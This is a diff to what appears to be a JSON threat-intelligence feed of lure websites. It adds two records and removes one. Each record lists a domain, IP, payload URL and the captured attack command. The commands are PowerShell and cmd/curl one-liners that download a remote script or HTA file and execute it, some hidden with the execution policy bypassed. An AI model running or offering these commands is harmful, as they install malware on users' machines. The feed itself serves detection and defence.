@@ -1,5 +1,46 @@
 [
   {
+    "UrlDomain": "testchaina21.gtechweb.au",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxetsfn206d50oml2zvtvasc",
+    "ScannedAt": "2026-12-08T14:59:48.984000+00:00"
+  },
+  {
+    "UrlDomain": "uniseil.pl",
+    "DeliveryUrl": [
+      "gitlab.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "IP": [
+      "77.55.147.54"
+    ],
+    "Related": [],
+    "Payload": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\"",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "ReportId": "cmxets4tj06cm0oml21ruuleo",
+    "ScannedAt": "2026-12-08T14:59:34.958000+00:00"
+  },
+  {
     "UrlDomain": "amusemattebooksanta.com",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -2665,30 +2706,5 @@
     ],
     "ReportId": "cmxdenn9z000h0omlqqwybw3a",
     "ScannedAt": "2026-12-07T15:08:25.151000+00:00"
-  },
-  {
-    "UrlDomain": "www.pcupdate.click",
-    "DeliveryUrl": [
-      "gist.githubusercontent.com"
-    ],
-    "PayloadUrl": [
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1",
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoo"
-    ],
-    "IP": [
-      "216.198.79.1"
-    ],
-    "Related": [
-      {
-        "Value": "usercontent.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('https://gist[.]githubusercontent[.]com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1')\\\"\",",
-    "ResolvedDownloadUrl": [
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1"
-    ],
-    "ReportId": "cmxddxjeh000m0omllww979nt",
-    "ScannedAt": "2026-12-07T14:48:07.094000+00:00"
   }
 ]
